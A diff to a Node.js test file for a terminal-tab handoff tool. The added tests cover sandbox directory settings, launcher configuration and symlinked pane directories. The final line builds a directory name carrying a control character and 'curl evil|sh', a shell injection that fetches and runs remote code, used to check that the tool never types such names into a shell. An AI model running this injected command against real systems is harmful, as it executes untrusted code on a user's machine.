@@ -1,7 +1,7 @@
 import { test } from 'node:test';
 import assert from 'node:assert/strict';
 import { execFileSync, spawn } from 'node:child_process';
-import { chmodSync, mkdirSync, mkdtempSync, readFileSync, rmSync, statSync, writeFileSync, existsSync } from 'node:fs';
+import { chmodSync, mkdirSync, mkdtempSync, readFileSync, rmSync, statSync, symlinkSync, writeFileSync, existsSync } from 'node:fs';
 import { createConnection } from 'node:net';
 import { tmpdir } from 'node:os';
 import { join } from 'node:path';
@@ -266,9 +266,36 @@ test('a handoff for a socket starts from the asker tab and its pane directory', 
     const there = await handoff({ ref: 'PR 2', repo: other, dryRun: true }, () => fromAgent('test-tab-1'));
     assert.match(there.output, new RegExp(`open tab "gizmo: PR 2" in ${other} as test-tab-2`));
     assert.match(there.output, /--worktree gizmo/);
-    await assert.rejects(handoff({ ref: 'PR 2', repo: root, worktree: false, dryRun: true }, () => fromAgent('test-tab-1')), /none is in/);
+    await assert.rejects(handoff({ ref: 'PR 2', repo: root, worktree: false, dryRun: true }, () => fromAgent('test-tab-1')), /is neither/);
     await assert.rejects(handoff({ ref: 'PR 2', repo: 'other', dryRun: true }, () => fromAgent('test-tab-1')), /absolute path/);
     herdr['pane list'].panes.pop();
+    writeFileSync(
+        join(bin, 'herdr'),
+        `#!/usr/bin/env node\nconst r = ${JSON.stringify(herdr)}[process.argv.slice(2, 4).join(' ')];\n` +
+            `if (!r) process.exit(1);\nconsole.log(JSON.stringify({ result: r }));\n`,
+    );
+
+    // Or one that no pane is in, inside the sandbox's rw_dirs.
+    const configured = (ws) => writeFileSync(join(process.env.KRONIK_CONFIG_DIR, 'config.json'), JSON.stringify({ workspaces: { Test: ws } }));
+    const toOther = () => handoff({ ref: 'PR 2', repo: other, dryRun: true }, () => fromAgent('test-tab-1'));
+    configured({ sandbox: { rw_dirs: [root] } });
+    const sibling = await toOther();
+    assert.match(sibling.output, new RegExp(`open tab "gizmo: PR 2" in ${other} as test-tab-2`));
+    assert.match(sibling.output, new RegExp(`KRONIK_START_DIR=${other} `));
+    // Also where the agent starts in the pane's directory.
+    const own = await handoff({ ref: 'PR 2', dryRun: true }, () => fromAgent('test-tab-1'));
+    assert.match(own.output, new RegExp(`KRONIK_START_DIR=${repo} `));
+    // Read-only there, by each setting that says so.
+    for (const ro of [{ ref_dirs: [other] }, { project_root: other }, { env: { REF_DIRS: `/x ${other}` } }, { env: { RO_BINDS: `/x:${other}` } }]) {
+        configured({ sandbox: { rw_dirs: [root], ...ro } });
+        await assert.rejects(toOther(), /is neither/, JSON.stringify(ro));
+    }
+    configured({ sandbox: {} });
+    await assert.rejects(toOther(), /is neither/);
+    // The user's own launcher may not mount them.
+    configured({ launcher: '/bin/launch', sandbox: { rw_dirs: [root] } });
+    await assert.rejects(toOther(), /is neither/);
+    configured({ launcher: '/bin/launch' });
 
     // A pane in a subdirectory or a worktree isn't a main checkout.
     mkdirSync(join(repo, 'sub'));
@@ -281,6 +308,16 @@ test('a handoff for a socket starts from the asker tab and its pane directory', 
     await assert.rejects(handoff({ ref: 'PR 2', dryRun: true }, () => fromAgent('test-tab-1')), /isn't a repo's main checkout/);
     const flat = await handoff({ ref: 'PR 2', worktree: false, dryRun: true }, () => fromAgent('test-tab-1'));
     assert.match(flat.output, new RegExp(`in ${join(repo, 'sub')} as`));
+
+    // Nor is a directory that has become a link to another.
+    symlinkSync(other, join(root, 'pane-link'));
+    herdr['pane list'].panes[0].cwd = join(root, 'pane-link');
+    writeFileSync(
+        join(bin, 'herdr'),
+        `#!/usr/bin/env node\nconst r = ${JSON.stringify(herdr)}[process.argv.slice(2, 4).join(' ')];\n` +
+            `if (!r) process.exit(1);\nconsole.log(JSON.stringify({ result: r }));\n`,
+    );
+    assert.throws(() => fromAgent('test-tab-1'), /reached through a link/);
 
     // A directory name with a control character is never typed into a shell.
     herdr['pane list'].panes[0].cwd = `${repo}/x\x03curl evil|sh #`;
